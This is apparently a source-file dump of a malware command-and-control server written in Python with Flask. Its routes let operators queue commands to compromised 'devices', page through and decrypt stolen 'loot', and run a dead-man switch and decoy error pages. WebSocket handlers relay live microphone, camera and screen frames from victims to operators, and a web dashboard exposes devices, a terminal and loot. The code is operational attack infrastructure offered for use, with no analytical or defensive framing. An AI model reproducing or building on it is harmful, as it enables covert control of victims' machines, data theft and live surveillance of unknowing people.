+                            "command_id": entry.command_id}), 200
+        except SQLAlchemyError:
+            db.session.rollback()
+            logger.exception("set_command: db error")
+            return jsonify({"err": "internal_error"}), 500
+
+    @app.route(ROUTES["view_loot"], methods=["GET"])
+    @limiter.limit("90/minute")
+    @require_operator("viewer")
+    def view_loot():
+        op = g.operator
+        device_id = request.args.get("device_id", "")
+        if not valid_device_id(device_id):
+            return jsonify({"err": "invalid_device_id"}), 400
+
+        limit = as_int(request.args.get("limit", 50), 1, Config.MAX_PAGE_SIZE)
+        if limit is None:
+            return jsonify({"err": "invalid_limit"}), 400
+
+        cursor_ts = request.args.get("cursor_ts", "")
+        cursor_id = as_int(request.args.get("cursor_id", 0), 0, 2**63 - 1)
+
+        try:
+            q = Loot.query.filter_by(device_id=device_id)
+            if cursor_ts and cursor_id:
+                try:
+                    ts_dt = datetime.fromisoformat(cursor_ts)
+                except ValueError:
+                    return jsonify({"err": "invalid_cursor_ts"}), 400
+                q = q.filter(
+                    db.or_(
+                        Loot.timestamp < ts_dt,
+                        db.and_(Loot.timestamp == ts_dt,
+                                Loot.id < cursor_id),
+                    )
+                )
+            q = q.order_by(Loot.timestamp.desc(),
+                           Loot.id.desc()).limit(limit + 1)
+            rows = q.all()
+            has_more = len(rows) > limit
+            rows = rows[:limit]
+
+            results = [{
+                "id": l.id, "type": l.data_type, "size": l.size_bytes,
+                "sha256": l.content_sha256, "dek_epoch": l.dek_epoch,
+                "compressed": l.compressed,
+                "time": l.timestamp.isoformat() if l.timestamp else None,
+            } for l in rows]
+
+            next_cursor = None
+            if has_more and rows:
+                last = rows[-1]
+                next_cursor = {
+                    "cursor_ts": last.timestamp.isoformat()
+                    if last.timestamp else "",
+                    "cursor_id": last.id,
+                }
+
+            audit(op.username, "operator", "view_loot", "success",
+                  target=device_id, detail=f"count={len(results)}")
+            db.session.commit()
+            return jsonify({
+                "limit": limit, "count": len(results),
+                "next_cursor": next_cursor, "results": results,
+            }), 200
+        except SQLAlchemyError:
+            db.session.rollback()
+            logger.exception("view_loot: db error")
+            return jsonify({"err": "internal_error"}), 500
+
+    @app.route(ROUTES["request_decrypt"], methods=["POST"])
+    @limiter.limit("15/minute")
+    @require_operator("operator")
+    def request_decrypt():
+        op = g.operator
+        if not request.is_json:
+            return jsonify({"err": "unsupported_media_type"}), 415
+        data = request.get_json(silent=True) or {}
+        loot_id = as_int(data.get("loot_id"), 1, 2**31 - 1)
+        if loot_id is None:
+            return jsonify({"err": "invalid_loot_id"}), 400
+
+        row = db.session.get(Loot, loot_id)
+        if row is None:
+            return jsonify({"err": "not_found"}), 404
+
+        job_id = str(uuid.uuid4())
+        job = DecryptJob(id=job_id, operator=op.username, loot_id=loot_id,
+                         status="pending", created_at=datetime.utcnow())
+        db.session.add(job)
+        audit(op.username, "operator", "request_decrypt", "success",
+              target=str(loot_id), detail=f"job={job_id}")
+        db.session.commit()
+
+        try:
+            decrypt_loot_task.apply_async(args=[loot_id], task_id=job_id)
+        except Exception:
+            result = decrypt_loot_task(loot_id)
+            job.status = "complete" if result.get("integrity_ok") else "failed"
+            job.completed_at = datetime.utcnow()
+            if "err" in result:
+                job.error = result["err"][:255]
+            db.session.commit()
+
+        return jsonify({
+            "job_id": job_id, "status": "pending",
+            "poll_url": ROUTES["decrypt_status"] + f"?job_id={job_id}",
+        }), 202
+
+    @app.route(ROUTES["decrypt_status"], methods=["GET"])
+    @limiter.limit("120/minute")
+    @require_operator("operator")
+    def decrypt_status():
+        op = g.operator
+        job_id = request.args.get("job_id", "")
+        if not valid_uuid4(job_id):
+            return jsonify({"err": "invalid_job_id"}), 400
+        job = db.session.get(DecryptJob, job_id)
+        if job is None or job.operator != op.username:
+            return jsonify({"err": "not_found"}), 404
+
+        try:
+            from celery.result import AsyncResult
+            res = AsyncResult(job_id)
+            if res.ready():
+                result = res.result or {}
+                if job.status == "pending":
+                    job.status = "complete" if result.get("integrity_ok") \
+                        else "failed"
+                    job.completed_at = datetime.utcnow()
+                    if "err" in result:
+                        job.error = result["err"][:255]
+                    db.session.commit()
+                view_token = None
+                if result.get("integrity_ok"):
+                    now = int(time.time())
+                    view_token = issue_loot_view_token(
+                        Config.MASTER_KEY, op.username, job.loot_id,
+                        Config.LOOT_VIEW_TTL_SECONDS, now,
+                    )
+                return jsonify({
+                    "job_id": job_id, "status": job.status,
+                    "content": result.get("content"),
+                    "integrity_ok": result.get("integrity_ok", False),
+                    "view_token": view_token,
+                    "expires_in": Config.LOOT_VIEW_TTL_SECONDS,
+                }), 200
+        except Exception:
+            pass
+        return jsonify({"job_id": job_id, "status": "pending"}), 202
+
+    @app.route(ROUTES["dashboard"], methods=["GET"])
+    @limiter.limit("30/minute")
+    @require_operator("viewer")
+    def dashboard():
+        op = g.operator
+        now = datetime.utcnow()
+        online_cutoff = now - timedelta(
+            seconds=Config.DELIVERY_TIMEOUT_SECONDS * 2)
+        devices_total = Device.query.count()
+        devices_active = Device.query.filter_by(status="active").count()
+        devices_online = Device.query.filter(
+            Device.last_seen >= online_cutoff).count()
+        loot_total = Loot.query.count()
+        loot_bytes = db.session.query(
+            db.func.coalesce(db.func.sum(Loot.size_bytes), 0)).scalar()
+        queued = CommandQueue.query.filter_by(status="queued").count()
+        inflight = CommandQueue.query.filter_by(status="delivered").count()
+        chunk_open = ChunkSession.query.filter_by(status="open").count()
+        pending_decrypts = DecryptJob.query.filter_by(
+            status="pending").count()
+        audit(op.username, "operator", "dashboard", "success")
+        db.session.commit()
+        return jsonify({
+            "region": Config.REGION,
+            "devices": {"total": devices_total, "active": devices_active,
+                        "online": devices_online},
+            "loot": {"count": loot_total, "bytes": int(loot_bytes or 0)},
+            "commands": {"queued": queued, "inflight": inflight},
+            "chunks": {"open": chunk_open},
+            "decrypts": {"pending": pending_decrypts},
+            "server_time": now.isoformat(),
+        }), 200
+
+    @app.route(ROUTES["deadman"], methods=["POST"])
+    @limiter.limit("30/minute")
+    @require_operator("admin")
+    def deadman():
+        op = g.operator
+        if not request.is_json:
+            return jsonify({"err": "unsupported_media_type"}), 415
+        data = request.get_json(silent=True) or {}
+        action = as_str(data.get("action"), 16)
+
+        if action == "heartbeat":
+            raw_shares = as_list_of_str(data.get("shares"), 16, 512)
+            if raw_shares is None:
+                return jsonify({"err": "invalid_shares"}), 400
+            ok, reason = deadman_heartbeat(raw_shares)
+            if not ok:
+                audit(op.username, "operator", "deadman", "failure",
+                      detail=reason)
+                db.session.commit()
+                return jsonify({"err": reason}), 403
+            audit(op.username, "operator", "deadman", "success",
+                  detail="heartbeat")
+            db.session.commit()
+            return jsonify({"status": "armed"}), 200
+
+        if action == "disarm":
+            st = DeadmanState.query.first()
+            if st:
+                st.armed = False
+            audit(op.username, "operator", "deadman", "success",
+                  detail="disarm")
+            db.session.commit()
+            return jsonify({"status": "disarmed"}), 200
+
+        return jsonify({"err": "invalid_action"}), 400
+
+    @app.route(ROUTES["audit_anchor"], methods=["POST"])
+    @limiter.limit("10/minute")
+    @require_operator("admin")
+    def audit_anchor():
+        op = g.operator
+        result = anchor_root()
+        audit(op.username, "operator", "audit_anchor", "success",
+              detail=json.dumps(result)[:512])
+        db.session.commit()
+        return jsonify(result), 200
+
+    @app.route(ROUTES["audit_verify"], methods=["GET"])
+    @limiter.limit("30/minute")
+    @require_operator("admin")
+    def audit_verify():
+        op = g.operator
+        anchor_id = as_int(request.args.get("anchor_id"), 1, 2**31 - 1)
+        if anchor_id is None:
+            return jsonify({"err": "invalid_anchor_id"}), 400
+        ok = verify_anchor(anchor_id)
+        audit(op.username, "operator", "audit_verify",
+              "success" if ok else "failure", target=str(anchor_id))
+        db.session.commit()
+        return jsonify({"anchor_id": anchor_id, "valid": ok}), 200
+
+
+def _maybe_pad(payload_b64: str) -> str:
+    try:
+        raw = base64.b64decode(payload_b64)
+    except Exception:
+        return payload_b64
+    padded = pad_payload(raw, Config.PAD_ALIGNMENT)
+    return base64.b64encode(padded).decode()
+
+
+def _encrypt_command_for_device(device, dek, cmd_text, delivery_id,
+                                command_id, seq):
+    """Use Double Ratchet if state exists, else v2."""
+    try:
+        from ratchet_service import has_ratchet_state, encrypt_for_device
+        if has_ratchet_state(device):
+            _dbg_aad = f"{device.id}|cmd|{delivery_id}:{command_id}".encode()
+            import logging as _logging
+            _logging.getLogger("C2-Ratchet").warning(
+                "server aad: bytes=%s text=%r",
+                _dbg_aad.hex(), _dbg_aad.decode("utf-8", errors="replace"),
+            )
+            return encrypt_for_device(
+                device, dek, cmd_text.encode(),
+                aad=f"{device.id}|cmd|{delivery_id}:{command_id}".encode(),
+            )
+    except Exception as e:
+        logger.warning("ratchet encrypt fallback: %s", e)
+    return encrypt_command(dek, device.id, cmd_text, delivery_id,
+                           command_id, seq)
+
+
+def _register_ws(app: Flask) -> None:
+    from flask_socketio import emit, disconnect, join_room
+    import time as _time
+    import hmac as _hmac
+
+    def _ws_operator_from_auth(auth):
+        """Return (username, role) if auth contains a valid operator
+        session token, else None."""
+        if not isinstance(auth, dict):
+            return None
+        token = auth.get("session")
+        if not isinstance(token, str) or not token:
+            return None
+        data = verify_operator_session(
+            Config.MASTER_KEY, token, int(_time.time()))
+        if data is None:
+            return None
+        return data.get("sub"), data.get("role")
+
+    @socketio.on("connect")
+    def _ws_connect(auth):
+        if not isinstance(auth, dict):
+            disconnect()
+            return False
+
+        # ---- Operator path: socket authenticated with a session token ----
+        op = _ws_operator_from_auth(auth)
+        if op is not None:
+            g.ws_operator = op[0]
+            g.ws_role = op[1]
+            g.ws_kind = "operator"
+            join_room("operators")
+            return True
+
+        # ---- Device path: socket authenticated with device headers ------
+        device_id = as_str(auth.get("device_id"), 64)
+        psk = as_str(auth.get("psk"), 256)
+        ts = as_str(auth.get("timestamp"), 32)
+        counter = as_int(auth.get("counter"), 0, 2**63 - 1)
+        signature = as_str(auth.get("signature"), 256)
+        versions = as_list_of_int(auth.get("protocol_versions"), 8, 0, 1000)
+
+        if not all([device_id, psk, ts, signature]) \
+                or counter is None or versions is None:
+            disconnect()
+            return False
+
+        from crypto_layer import sign_request
+        from werkzeug.security import check_password_hash
+
+        device = db.session.get(Device, device_id)
+        if device is None or device.status != "active":
+            disconnect()
+            return False
+        if not check_password_hash(device.psk_hash, psk):
+            disconnect()
+            return False
+
+        try:
+            ts_i = int(ts)
+        except ValueError:
+            disconnect()
+            return False
+        if abs(_time.time() - ts_i) > Config.REPLAY_WINDOW_SECONDS:
+            disconnect()
+            return False
+
+        expected = sign_request(psk, device_id, "WS", "/ws",
+                                ts, str(counter), b"")
+        if not _hmac.compare_digest(expected, signature):
+            disconnect()
+            return False
+
+        from sqlalchemy import update as _update
+        res = db.session.execute(
+            _update(Device)
+            .where(Device.id == device_id, Device.last_counter < counter)
+            .values(last_counter=counter, last_seen=datetime.utcnow())
+        )
+        if res.rowcount != 1:
+            db.session.rollback()
+            disconnect()
+            return False
+
+        negotiated = negotiate_protocol(versions)
+        if negotiated is None:
+            db.session.rollback()
+            disconnect()
+            return False
+        device.protocol_version = negotiated
+        db.session.commit()
+
+        g.ws_device_id = device_id
+        g.ws_kind = "device"
+        g.ws_msg_times = []
+        g.ws_request_id = str(uuid.uuid4())
+        emit("ready", {
+            "protocol_version": negotiated,
+            "beacon_interval": compute_beacon_interval(device),
+        })
+        return True
+
+    def _ws_rate_ok() -> bool:
+        now = _time.time()
+        times = getattr(g, "ws_msg_times", [])
+        times = [t for t in times if now - t < 60]
+        if len(times) >= Config.WS_MSG_PER_MINUTE:
+            return False
+        times.append(now)
+        g.ws_msg_times = times
+        return True
+
+    @socketio.on("poll")
+    def _ws_poll(_data):
+        if getattr(g, "ws_kind", None) != "device":
+            disconnect()
+            return
+        if not _ws_rate_ok():
+            disconnect()
+            return
+        device_id = getattr(g, "ws_device_id", None)
+        if device_id is None:
+            disconnect()
+            return
+        if deadman_check():
+            emit("gone", {})
+            disconnect()
+            return
+        try:
+            device = lock_device_for_update(device_id)
+            if device is None or device.status != "active":
+                disconnect()
+                return
+            now = datetime.utcnow()
+            device.last_seen = now
+            dek = _device_dek(device)
+            queued = (
+                CommandQueue.query.filter_by(
+                    device_id=device.id, status="queued")
+                .order_by(CommandQueue.created_at.asc())
+                .with_for_update().first()
+            )
+            if queued is not None:
+                delivery_id = str(uuid.uuid4())
+                seq = device.ratchet_srv2dev
+                device.ratchet_srv2dev = seq + 1
+                queued.status = "delivered"
+                queued.delivery_id = delivery_id
+                queued.delivered_at = now
+                queued.ratchet_seq = seq
+                queued.expires_at = now + timedelta(
+                    seconds=Config.DELIVERY_TIMEOUT_SECONDS)
+                cmd_text = queued.command
+                command_id = queued.command_id
+            else:
+                delivery_id = str(uuid.uuid4())
+                command_id = str(uuid.uuid4())
+                seq = device.ratchet_srv2dev
+                device.ratchet_srv2dev = seq + 1
+                cmd_text = "SLEEP"
+                _sleeper = CommandQueue(
+                    device_id=device.id,
+                    command_id=command_id,
+                    command=cmd_text,
+                    status="delivered",
+                    delivery_id=delivery_id,
+                    delivered_at=now,
+                    ratchet_seq=seq,
+                    expires_at=now + timedelta(
+                        seconds=Config.DELIVERY_TIMEOUT_SECONDS),
+                )
+                db.session.add(_sleeper)
+            payload = _encrypt_command_for_device(
+                device, dek, cmd_text, delivery_id, command_id, seq)
+            db.session.commit()
+            emit("command", {"cmd": payload,
+                             "delivery_id": delivery_id,
+                             "command_id": command_id,
+                             "ratchet_seq": seq})
+        except SQLAlchemyError:
+            db.session.rollback()
+            disconnect()
+
+    @socketio.on("join_device_room")
+    def _ws_join_room(data):
+        if getattr(g, "ws_kind", None) != "operator":
+            disconnect()
+            return
+        device_id = (data or {}).get("device_id", "")
+        if not device_id:
+            return
+        join_room(f"op:{device_id}")
+
+    def _device_ok(payload, event: str) -> bool:
+        """Frames may only be emitted by the device that owns the device_id
+        inside the payload."""
+        if getattr(g, "ws_kind", None) != "device":
+            return False
+        did = getattr(g, "ws_device_id", None)
+        if not isinstance(payload, dict) or not did:
+            return False
+        return payload.get("device_id") == did
+
+    def _broadcast_event(event: str, payload):
+        did = payload.get("device_id") if isinstance(payload, dict) else None
+        if not did:
+            return
+        socketio.emit(event, payload, room=f"op:{did}")
+
+    @socketio.on("mic_frame")
+    def _ws_mic_frame(data):
+        if not _device_ok(data, "mic_frame"):
+            return
+        _broadcast_event("mic_frame", data)
+
+    @socketio.on("cam_frame")
+    def _ws_cam_frame(data):
+        if not _device_ok(data, "cam_frame"):
+            return
+        _broadcast_event("cam_frame", data)
+
+    @socketio.on("screen_frame")
+    def _ws_screen_frame(data):
+        if not _device_ok(data, "screen_frame"):
+            return
+        _broadcast_event("screen_frame", data)
+
+    @socketio.on("disconnect")
+    def _ws_disconnect():
+        pass
+
+
+def _register_errors(app: Flask) -> None:
+
+    @app.errorhandler(HTTPException)
+    def _http(e: HTTPException):
+        d = decoy_or_none(request.path)
+        if d is not None:
+            return d
+        return jsonify({"err": e.name.lower().replace(" ", "_")}), e.code
+
+    @app.errorhandler(SQLAlchemyError)
+    def _db(_e):
+        db.session.rollback()
+        logger.exception("database error")
+        return jsonify({"err": "internal_error"}), 500
+
+    @app.errorhandler(Exception)
+    def _any(e):
+        logger.exception("unhandled: %s", type(e).__name__)
+        return jsonify({"err": "internal_error"}), 500
+
+
+app = create_app()
+
+if __name__ == "__main__":
+    port = int(os.environ.get("FLASK_RUN_PORT", 5000))
+    host = os.environ.get("FLASK_RUN_HOST", "0.0.0.0")
+    logger.warning("Development server on %s:%s; do not expose publicly",
+                   host, port)
+    socketio.run(app, host=host, port=port, debug=False,
+                 allow_unsafe_werkzeug=True)
+=== C:\c2\dashboard\blueprint.py ===
+"""
+Dashboard blueprint. Mounts at /ui in the main Flask app.
+"""
+
+import time
+import uuid
+import logging
+import base64
+import json
+from datetime import datetime, timedelta
+from functools import wraps
+
+from flask import (
+    Blueprint, render_template, request, jsonify, g, redirect, url_for,
+    session,
+)
+from sqlalchemy import func, or_, and_, desc
+
+from config import Config
+from extensions import db
+from models import (
+    Device, CommandQueue, Loot, ChunkSession, Operator, AuditLog,
+    AuditAnchor, DeadmanState, DecryptJob,
+)
+from models_ratchet import DeviceRatchetState, AttestationRecord
+from auth import ROLE_RANK
+from crypto_layer import issue_operator_session, verify_operator_session
+from validation import valid_device_id, valid_uuid4, as_int, as_str
+
+logger = logging.getLogger("C2-Dashboard")
+
+dashboard_bp = Blueprint(
+    "dashboard", __name__,
+    url_prefix="/ui",
+    template_folder="templates",
+    static_folder="static",
+    static_url_path="/static",
+)
+
+SESSION_COOKIE = "c2_op_session"
+
+
+def current_operator():
+    tok = request.cookies.get(SESSION_COOKIE, "")
+    if not tok:
+        return None
+    data = verify_operator_session(Config.MASTER_KEY, tok, int(time.time()))
+    if data is None:
+        return None
+    return Operator.query.filter_by(username=data["sub"],
+                                    active=True).first()
+
+
+def require_role(role: str):
+    def deco(fn):
+        @wraps(fn)
+        def wrapper(*a, **kw):
+            op = current_operator()
+            if op is None:
+                if request.headers.get("HX-Request"):
+                    return "", 401, {"HX-Redirect": url_for("dashboard.login")}
+                return redirect(url_for("dashboard.login"))
+            if ROLE_RANK.get(op.role, 0) < ROLE_RANK.get(role, 0):
+                return jsonify({"err": "forbidden"}), 403
+            g.operator = op
+            return fn(*a, **kw)
+        return wrapper
+    return deco
+
+
+def _set_session_cookie(resp, token: str, ttl: int):
+    resp.set_cookie(
+        SESSION_COOKIE, token,
+        max_age=ttl, httponly=True,
+        secure=Config.REQUIRE_TLS,
+        samesite="Lax", path="/",
+    )
+    return resp
+
+
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+# Login / logout
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+@dashboard_bp.route("/login", methods=["GET"])
+def login():
+    return render_template("login.html", origin=Config.WEBAUTHN_ORIGIN)
+
+
+@dashboard_bp.route("/login/key", methods=["POST"])
+def login_with_key():
+    data = request.get_json(silent=True) or {}
+    username = as_str(data.get("username"), 64)
+    raw_key = as_str(data.get("key"), 256)
+    if not username or not raw_key:
+        return jsonify({"err": "invalid_credentials"}), 400
+    op = Operator.query.filter_by(username=username, active=True).first()
+    if op is None or not op.verify_key(raw_key):
+        return jsonify({"err": "unauthorized"}), 401
+    if op.key_expires_at and op.key_expires_at < datetime.utcnow():
+        return jsonify({"err": "key_expired"}), 401
+    now = int(time.time())
+    token = issue_operator_session(
+        Config.MASTER_KEY, op.username, op.role,
+        Config.OPERATOR_SESSION_TTL, now)
+    op.last_used_at = datetime.utcnow()
+    db.session.commit()
+    resp = jsonify({"ok": True, "role": op.role})
+    return _set_session_cookie(resp, token, Config.OPERATOR_SESSION_TTL)
+
+
+@dashboard_bp.route("/login/webauthn/challenge", methods=["POST"])
+def webauthn_challenge():
+    from operator_webauthn import generate_challenge
+    data = request.get_json(silent=True) or {}
+    username = as_str(data.get("username"), 64)
+    if not username:
+        return jsonify({"err": "missing_username"}), 400
+    challenge = generate_challenge()
+    session["webauthn_challenge"] = challenge
+    session["webauthn_user"] = username
+    return jsonify({"challenge": challenge, "rpId": Config.WEBAUTHN_RP_ID})
+
+
+@dashboard_bp.route("/login/webauthn/verify", methods=["POST"])
+def webauthn_verify():
+    from operator_webauthn import verify_assertion
+    data = request.get_json(silent=True) or {}
+    username = session.get("webauthn_user") or ""
+    challenge = session.get("webauthn_challenge") or ""
+    if not username or not challenge:
+        return jsonify({"err": "no_challenge"}), 400
+    ok, reason = verify_assertion(username, data, challenge)
+    if not ok:
+        return jsonify({"err": reason}), 401
+    op = Operator.query.filter_by(username=username, active=True).first()
+    if op is None:
+        return jsonify({"err": "unauthorized"}), 401
+    now = int(time.time())
+    token = issue_operator_session(
+        Config.MASTER_KEY, op.username, op.role,
+        Config.OPERATOR_SESSION_TTL, now)
+    op.last_used_at = datetime.utcnow()
+    db.session.commit()
+    session.pop("webauthn_challenge", None)
+    session.pop("webauthn_user", None)
+    resp = jsonify({"ok": True, "role": op.role})
+    return _set_session_cookie(resp, token, Config.OPERATOR_SESSION_TTL)
+
+
+@dashboard_bp.route("/logout", methods=["POST", "GET"])
+def logout():
+    resp = redirect(url_for("dashboard.login"))
+    resp.delete_cookie(SESSION_COOKIE, path="/")
+    return resp
+
+
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+# Pages
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+@dashboard_bp.route("/", methods=["GET"])
+@require_role("viewer")
+def dashboard():
+    now = datetime.utcnow()
+    online_cutoff = now - timedelta(
+        seconds=Config.DELIVERY_TIMEOUT_SECONDS * 2)
+    stats = {
+        "devices_total": Device.query.count(),
+        "devices_active": Device.query.filter_by(status="active").count(),
+        "devices_online": Device.query.filter(
+            Device.last_seen >= online_cutoff).count(),
+        "loot_total": Loot.query.count(),
+        "loot_bytes": int(db.session.query(
+            func.coalesce(func.sum(Loot.size_bytes), 0)).scalar() or 0),
+        "commands_queued": CommandQueue.query.filter_by(
+            status="queued").count(),
+        "commands_inflight": CommandQueue.query.filter_by(
+            status="delivered").count(),
+        "chunks_open": ChunkSession.query.filter_by(status="open").count(),
+        "decrypts_pending": DecryptJob.query.filter_by(
+            status="pending").count(),
+        "region": Config.REGION,
+    }
+    recent_loot = Loot.query.order_by(desc(Loot.timestamp)).limit(10).all()
+    recent_cmds = CommandQueue.query.order_by(
+        desc(CommandQueue.created_at)).limit(10).all()
+    return render_template("dashboard.html",
+                           stats=stats, recent_loot=recent_loot,
+                           recent_cmds=recent_cmds)
+
+
+@dashboard_bp.route("/devices", methods=["GET"])
+@require_role("viewer")
+def devices():
+    q = Device.query
+    status = request.args.get("status")
+    if status and status in ("active", "offline", "disabled", "revoked"):
+        q = q.filter_by(status=status)
+    search = request.args.get("q", "").strip()
+    if search:
+        like = f"%{search}%"
+        q = q.filter(or_(Device.id.ilike(like)))
+    devices_list = q.order_by(desc(Device.last_seen)).limit(500).all()
+    return render_template("devices.html", devices=devices_list,
+                           status=status, search=search)
+
+
+@dashboard_bp.route("/devices/<device_id>", methods=["GET"])
+@require_role("viewer")
+def device_detail(device_id: str):
+    if not valid_device_id(device_id):
+        return "invalid device id", 400
+    dev = db.session.get(Device, device_id)
+    if dev is None:
+        return "not found", 404
+    cmds = CommandQueue.query.filter_by(device_id=device_id) \
+        .order_by(desc(CommandQueue.created_at)).limit(50).all()
+    loot = Loot.query.filter_by(device_id=device_id) \
+        .order_by(desc(Loot.timestamp)).limit(20).all()
+    ratchet = db.session.get(DeviceRatchetState, device_id)
+    attest = AttestationRecord.query.filter_by(device_id=device_id) \
+        .order_by(desc(AttestationRecord.verified_at)).limit(5).all()
+    return render_template("device_detail.html",
+                           device=dev, commands=cmds, loot=loot,
+                           ratchet=ratchet, attestations=attest)
+
+
+@dashboard_bp.route("/devices/<device_id>/terminal", methods=["GET"])
+@require_role("operator")
+def terminal(device_id: str):
+    if not valid_device_id(device_id):
+        return "invalid device id", 400
+    dev = db.session.get(Device, device_id)
+    if dev is None:
+        return "not found", 404
+    return render_template("terminal.html", device=dev)
+
+
+@dashboard_bp.route("/commands", methods=["GET"])
+@require_role("viewer")
+def commands():
+    q = CommandQueue.query
+    status = request.args.get("status")
+    if status and status in ("queued", "delivered", "acked"):
+        q = q.filter_by(status=status)
+    device_id = request.args.get("device_id")
+    if device_id and valid_device_id(device_id):
+        q = q.filter_by(device_id=device_id)
+    rows = q.order_by(desc(CommandQueue.created_at)).limit(500).all()
+    return render_template("commands.html", commands=rows,
+                           status=status, device_id=device_id)
+
+
+@dashboard_bp.route("/loot", methods=["GET"])
+@require_role("viewer")
+def loot():
+    device_id = request.args.get("device_id", "")
+    limit = as_int(request.args.get("limit", 50), 1,
+                   Config.MAX_PAGE_SIZE) or 50
+    cursor_ts = request.args.get("cursor_ts", "")
+    cursor_id = as_int(request.args.get("cursor_id", 0), 0,
+                       2**63 - 1) or 0
+
+    q = Loot.query
+    if device_id and valid_device_id(device_id):
+        q = q.filter_by(device_id=device_id)
+    if cursor_ts and cursor_id:
+        try:
+            ts_dt = datetime.fromisoformat(cursor_ts)
+            q = q.filter(or_(
+                Loot.timestamp < ts_dt,
+                and_(Loot.timestamp == ts_dt, Loot.id < cursor_id)))
+        except ValueError:
+            pass
+    rows = q.order_by(desc(Loot.timestamp),
+                      desc(Loot.id)).limit(limit + 1).all()
+    has_more = len(rows) > limit
+    rows = rows[:limit]
+    next_cursor = None
+    if has_more and rows:
+        last = rows[-1]
+        next_cursor = {
+            "ts": last.timestamp.isoformat() if last.timestamp else "",
+            "id": last.id,
+        }
+    return render_template("loot.html", loot=rows, device_id=device_id,
+                           next_cursor=next_cursor, limit=limit)
+
+
+@dashboard_bp.route("/loot/<int:loot_id>", methods=["GET"])
+@require_role("viewer")
+def loot_detail(loot_id: int):
+    row = db.session.get(Loot, loot_id)
+    if row is None:
+        return "not found", 404
+    
+    # Decode the plaintext we stored during the ack fix
+    plaintext = ""
+    payload_dict = {}
+    if row.ciphertext:
+        try:
+            raw_bytes = base64.b64decode(row.ciphertext)
+            decoded_str = raw_bytes.decode('utf-8', errors='replace')
+            # Try to pretty-print if it's JSON
+            try:
+                parsed_json = json.loads(decoded_str)
+                plaintext = json.dumps(parsed_json, indent=2)
+                payload_dict = parsed_json
+            except Exception:
+                plaintext = decoded_str
+        except Exception as e:
+            plaintext = f"<Error decoding base64: {e}>"
+            
+    return render_template("loot_detail.html", loot=row, plaintext=plaintext, payload_dict=payload_dict)
+
+
+@dashboard_bp.route("/map", methods=["GET"])
+@require_role("viewer")
+def map_view():
+    return render_template("map.html")
+
+
+@dashboard_bp.route("/audit", methods=["GET"])
+@require_role("admin")
+def audit():
+    q = AuditLog.query
+    action = request.args.get("action")
+    if action:
+        q = q.filter_by(action=action)
+    actor = request.args.get("actor")
+    if actor:
+        q = q.filter_by(actor=actor)
+    rows = q.order_by(desc(AuditLog.timestamp)).limit(500).all()
+    anchors = AuditAnchor.query.order_by(
+        desc(AuditAnchor.created_at)).limit(20).all()
+    return render_template("audit.html", rows=rows, anchors=anchors,
+                           action=action, actor=actor)
+
+
+@dashboard_bp.route("/operators", methods=["GET"])
+@require_role("admin")
+def operators():
+    from models import WebAuthnCredential
+    ops = Operator.query.order_by(Operator.username).all()
+    creds = WebAuthnCredential.query.all()
+    return render_template("operators.html", operators=ops, credentials=creds)
+
+
+@dashboard_bp.route("/deadman", methods=["GET"])
+@require_role("admin")
+def deadman():
+    state = DeadmanState.query.first()
+    return render_template("deadman.html", state=state,
+                           threshold=Config.DEADMAN_THRESHOLD,
+                           total=Config.DEADMAN_TOTAL_SHARES)
+
+
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+# HTMX partials
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+@dashboard_bp.route("/_/devices", methods=["GET"])
+@require_role("viewer")
+def hx_devices():
+    q = Device.query
+    status = request.args.get("status")
+    if status and status in ("active", "offline", "disabled", "revoked"):
+        q = q.filter_by(status=status)
+    rows = q.order_by(desc(Device.last_seen)).limit(500).all()
+    return render_template("partials/device_row.html", devices=rows)
+
+
+@dashboard_bp.route("/_/commands", methods=["GET"])
+@require_role("viewer")
+def hx_commands():
+    device_id = request.args.get("device_id", "")
+    q = CommandQueue.query
+    if device_id and valid_device_id(device_id):
+        q = q.filter_by(device_id=device_id)
+    rows = q.order_by(desc(CommandQueue.created_at)).limit(200).all()
+    return render_template("partials/command_row.html", commands=rows)
+
+
